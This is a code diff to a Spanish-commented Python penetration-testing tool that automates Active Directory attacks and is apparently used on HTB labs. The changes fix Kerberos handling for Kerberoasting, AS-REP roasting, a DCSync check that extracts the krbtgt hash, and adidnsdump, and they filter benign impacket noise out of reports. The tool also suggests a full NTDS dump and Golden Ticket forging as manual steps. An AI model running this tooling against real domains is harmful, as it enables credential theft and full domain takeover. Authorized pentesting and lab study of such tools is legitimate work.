@@ -3847,7 +3847,14 @@ def _strip_nxc_noise(cmd, output):
                 i += 1
             kept.append("[traceback de Python de nxc omitido" + (f": {exc[:200]}" if exc else "")
                         + " — completo en commands.log]")
-        elif not (_NXC_NOISE_RE.search(line) or _NXC_OBJREPR_RE.search(line) or _NXC_CONT_RE.match(line)):
+        elif not (_NXC_NOISE_RE.search(line) or _NXC_OBJREPR_RE.search(line) or _NXC_CONT_RE.match(line)
+                  or "unpack requires a buffer of" in line):
+            # 'struct.error: unpack requires a buffer of N bytes' es el fallo INTERNO de impacket al
+            # parsear una respuesta DCERPC/DCOM truncada o vacía — lo típico del probe `nxc wmi`
+            # contra un DC que no completa la negociación DCOM (visto en vivo: "2 bytes"), hermano del
+            # "unpack requires a buffer of 1 bytes" de SMBv1 (ver _NXC_NOISE_RE). nxc lo traga y sigue;
+            # a veces el RichHandler lo parte y la cola SIN el sufijo '.py:NNN' se colaba cruda al
+            # informe. Nunca es contenido útil para un humano. La salida entera sigue en commands.log.
             kept.append(line)
     return "\n".join(kept)
 
@@ -19163,6 +19170,19 @@ def _tool_error_line(out):
     return errs[-1].strip()[:200] if errs else ""
 
 
+def _strip_ccache_noise(out):
+    """Quita la línea benigna '[-] CCache file is not found. Skipping...' que imprimen
+    GetUserSPNs/GetNPUsers/secretsdump con '-k' cuando KRB5CCNAME no apunta a un ccache: impacket
+    la registra (LOG.critical, krb5/ccache.py) y ACTO SEGUIDO pide su propio TGT con la contraseña
+    y continúa — NO es un fallo (confirmado en el código de impacket 0.13: CCache.loadFile(None)
+    avisa y devuelve None → getTGT cae a getKerberosTGT con la credencial). Sin esto se colaba
+    cruda al informe y parecía un error. _tool_error_line ya la ignora para clasificar; esto la
+    quita también de lo que se MUESTRA. Puro → testeable sin red."""
+    if not out:
+        return out
+    return "\n".join(ln for ln in out.splitlines() if "CCache file is not found" not in ln)
+
+
 def _surface_acl_abuse(res, nxc, ip, u, secret, is_hash, domain, base_dn, auth_args, shown_auth, seen):
     """Mini-BloodHound de UNA pregunta: ¿esta credencial tiene una ruta DIRECTA a Domain Admin
     por una ACL mal puesta, sin necesidad de BloodHound/Neo4j? Con 'nxc -M daclread' (filtrando
@@ -20027,7 +20047,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                 if _tomb_via_ldapsearch:
                     _tomb_cmds.append(
                         f"Restore-ADObject -Identity '{_o['id']}'   # RESTAURA {_who} (paso MANUAL: ESCRIBE en AD) — "
-                        "PowerShell en una sesión del dominio con esta cuenta (p. ej. por WinRM)")
+                        f"PowerShell en una sesión del dominio con la cuenta «{u}» (la que leyó estos objetos "
+                        "eliminados: es la que tiene el permiso delegado para restaurarlos; p. ej. por WinRM)")
                 else:
                     _tomb_cmds.append(
                         f"{nxc} ldap {ip} {shown_auth} -M tombstone -o ACTION=restore ID={_o['id']}   # RESTAURA "
@@ -20744,7 +20765,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                    + ("-hashes *** " if is_hash else "")
                    + ("-k -dc-host " + dc_host + " " if (use_krb and dc_host) else ("-k " if use_krb else ""))
                    + f"-request -dc-ip {ip} -outputfile {kerb_outfile}")
-        _step(res, k_shown, n > 0 and rc is not None, mask(out),
+        _step(res, k_shown, n > 0 and rc is not None, mask(_strip_ccache_noise(out)),
               note="Kerberoast (cuentas con SPN): TGS para TODAS las cuentas con SPN del dominio — "
                    "vuelca hashes crackeables con hashcat/john"
                    + (" — CORTADO por timeout" if (rc is None and _getuserspns_have) else "")
@@ -20802,7 +20823,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                    + ("-hashes *** " if is_hash else "")
                    + ("-k -dc-host " + dc_host + " " if (use_krb and dc_host) else ("-k " if use_krb else ""))
                    + f"-request -dc-ip {ip} -outputfile {asrep_outfile}")
-        _step(res, g_shown, n > 0 and rc is not None, mask(out),
+        _step(res, g_shown, n > 0 and rc is not None, mask(_strip_ccache_noise(out)),
               note="AS-REP (cuentas sin preauth): consulta LDAP directa por TODAS las roasteables del "
                    "dominio (no depende de wordlist) — vuelca hashes crackeables con hashcat/john"
                    + (" — CORTADO por timeout" if (rc is None and _getnpusers_have) else "")
@@ -21318,12 +21339,22 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         # sin '-k' aquí secretsdump negocia NTLM y falla, y el DCSync-check se reportaba en
         # silencio como "sin derechos" (falso negativo) en vez de "no se pudo comprobar".
         auth_s = (["-hashes", _impacket_hashes(secret)] if is_hash else []) + (["-k"] if use_krb else [])
-        real_target = f"{domain}/{u}:{'' if is_hash else (secret or '')}@{ip}"
-        shown_target = f"{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}@{ip}"
+        # use_krb: secretsdump hace kerberosLogin y pide el SPN 'cifs/<nombre tras @>'. Si ahí va
+        # la IP, el SPN 'cifs/10.x.x.x' NO existe en el KDC y la conexión falla ANTES de replicar
+        # nada → el DCSync-check se reportaba como "no se pudo comprobar" aun con la credencial
+        # válida (visto en vivo contra HTB Voleur con NTLM restringido). Con Kerberos el '@' debe
+        # ser el FQDN del DC (SPN real) y se conecta igual a la IP vía '-target-ip'; '-dc-ip' fija
+        # el KDC por IP (en lab el dominio no siempre resuelve). Confirmado en el código de
+        # secretsdump 0.13: __remoteHost=target_ip (conexión), __kdcHost=dc_ip, SPN=remoteName (@).
+        _sd_host = dc_host if (use_krb and dc_host) else ip
+        _sd_dcip = ["-dc-ip", ip] if use_krb else []
+        _sd_dcip_shown = f"-dc-ip {ip} " if use_krb else ""
+        real_target = f"{domain}/{u}:{'' if is_hash else (secret or '')}@{_sd_host}"
+        shown_target = f"{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}@{_sd_host}"
         shown_hs = "-hashes *** " if is_hash else ""   # misma convención que GetUserSPNs/GetNPUsers
         shown_krb = "-k " if use_krb else ""
         rc, out = _run_capture_retry(
-            [secretsdump] + auth_s + ["-just-dc-user", "krbtgt", "-target-ip", ip, real_target],
+            [secretsdump] + auth_s + _sd_dcip + ["-just-dc-user", "krbtgt", "-target-ip", ip, real_target],
             timeout=90, quiet=True)
         krbtgt_hash = _secretsdump_hash(out, "krbtgt")
         # El nombre MOSTRADO (step y next) es el MISMO binario ya resuelto arriba
@@ -21331,8 +21362,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         # operador en Kali: el paso que de verdad se ejecutó usa el binario correcto
         # (impacket-secretsdump, ahí resuelto), pero el texto mostrado/sugerido decía
         # siempre "secretsdump.py", un nombre que ese Kali no tiene instalado así.
-        _step(res, f"{secretsdump} {shown_hs}{shown_krb}-just-dc-user krbtgt -target-ip {ip} {shown_target}",
-              bool(krbtgt_hash), mask(out),
+        _step(res, f"{secretsdump} {shown_hs}{shown_krb}{_sd_dcip_shown}-just-dc-user krbtgt -target-ip {ip} {shown_target}",
+              bool(krbtgt_hash), mask(_strip_ccache_noise(out)),
               note="DCSync: ¿tiene esta credencial derechos de replicación (DS-Replication-Get-Changes"
                    "[-All])? Solo se pide el hash de krbtgt (no el NTDS completo) para confirmar el "
                    "derecho sin hacer el volcado masivo")
@@ -21343,7 +21374,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                 f"{krbtgt_hash}. Es la llave maestra del dominio → Golden Ticket (forja tickets "
                 "para CUALQUIER usuario) o volcado COMPLETO de NTDS (paso MANUAL)"))
             res["next"].append(
-                f"{secretsdump} {shown_hs}{shown_krb}-just-dc {shown_target}   # DCSync confirmado arriba: "
+                f"{secretsdump} {shown_hs}{shown_krb}{_sd_dcip_shown}-just-dc {shown_target}   # DCSync confirmado arriba: "
                 "vuelca TODO NTDS (paso MANUAL de alto impacto, no se encadena solo)")
             # P7-A (operator-asked): el Golden Ticket es una cadena MANUAL completa — forjar →
             # usar — con el hash de krbtgt YA puesto. Antes solo se nombraba 'ticketer.py' sin el
@@ -21404,11 +21435,20 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     # fuente de adidnsdump (dnsdump.py): '-p' acepta contraseña O hash 'LM:NT', y
     # vuelca a '--outfile' en 'type,name,value' (sin cabecera "éxito" parseable más
     # allá de contar filas del CSV resultante).
+    # use_krb (NTLM restringido en el DC): por defecto adidnsdump hace un bind NTLM y falla con
+    # 'invalidCredentials (49)' aunque la credencial sea buena (visto en vivo contra HTB Voleur).
+    # dnsdump.py soporta '-k/--kerberos' (bind SASL/GSSAPI) + '-dc-ip' (KDC); con '-p' pide su
+    # propio TGT vía bind_kerberos (ldap3_ad_auth), sin kinit aparte. Kerberos exige el FQDN del
+    # DC en el host (el SPN es 'ldap/<host>'), no la IP → si use_krb y NO hay dc_host, no se puede
+    # lanzar bien: se deja como next-step manual en vez de ejecutar un comando roto.
     adidnsdump = _adidnsdump_bin()
-    if adidnsdump and domain:
+    adns_user = f"{domain}\\{u}" if domain else ""
+    if adidnsdump and domain and (dc_host or not use_krb):
         dns_outfile = str(base / "adidnsdump_records.csv") if base else "adidnsdump_records.csv"
-        adns_user = f"{domain}\\{u}"
         adns_pw = _impacket_hashes(secret) if is_hash else (secret or "")
+        adns_krb = ["-k", "-dc-ip", ip] if use_krb else []
+        adns_host = f"ldap://{dc_host}" if use_krb else f"ldap://{ip}"
+        adns_krb_shown = f"-k -dc-ip {ip} " if use_krb else ""
         # Borra un CSV de una ejecución/--resume anterior: si adidnsdump falla ahora, no se deben
         # informar como actuales registros viejos (auditoría E4).
         try:
@@ -21416,7 +21456,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         except OSError:
             pass
         _adrc, _adout = _run_capture_retry(
-            [adidnsdump, "-u", adns_user, "-p", adns_pw, "--outfile", dns_outfile, f"ldap://{ip}"],
+            [adidnsdump, "-u", adns_user, "-p", adns_pw] + adns_krb + ["--outfile", dns_outfile, adns_host],
             timeout=90, quiet=True)
         dns_recs = []
         try:
@@ -21424,7 +21464,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                 dns_recs = _parse_adidnsdump_csv(fh.read())
         except OSError as _swallowed:
             _dbg('no pude leer el volcado DNS', _swallowed)
-        adns_shown = f"adidnsdump -u {shlex.quote(adns_user)} -p *** --outfile {dns_outfile} ldap://{ip}"
+        adns_shown = f"adidnsdump -u {shlex.quote(adns_user)} -p *** {adns_krb_shown}--outfile {dns_outfile} {adns_host}"
         _step(res, adns_shown, bool(dns_recs), f"{len(dns_recs)} registro(s) en {dns_outfile}"
               + (f"\n{mask(_adout)}" if not dns_recs and _adout else ""),
               note="DNS interno del dominio vía LDAP (no depende de AXFR) — equipos/servicios que ni "
@@ -21434,6 +21474,11 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
             more = f" (+{len(dns_recs) - 8} más)" if len(dns_recs) > 8 else ""
             res["findings"].append(("info",
                 f"LDAP (cred {u}): adidnsdump — {len(dns_recs)} registro(s) DNS interno(s) → {dns_outfile} — {sample}{more}"))
+    elif adidnsdump and domain and use_krb and not dc_host:
+        res["next"].append(
+            f"adidnsdump -u {shlex.quote(adns_user)} -p *** -k -dc-ip {ip} ldap://FQDN-DEL-DC   # DNS interno vía "
+            "LDAP por Kerberos (NTLM restringido en el DC) — sustituye FQDN-DEL-DC por el nombre del DC "
+            "(Kerberos exige el FQDN, no la IP)")
     elif adidnsdump and not domain:
         res["next"].append(
             f"adidnsdump -u DOMINIO\\\\{shlex.quote(u)} -p *** ldap://{ip}   # DNS interno vía LDAP — "
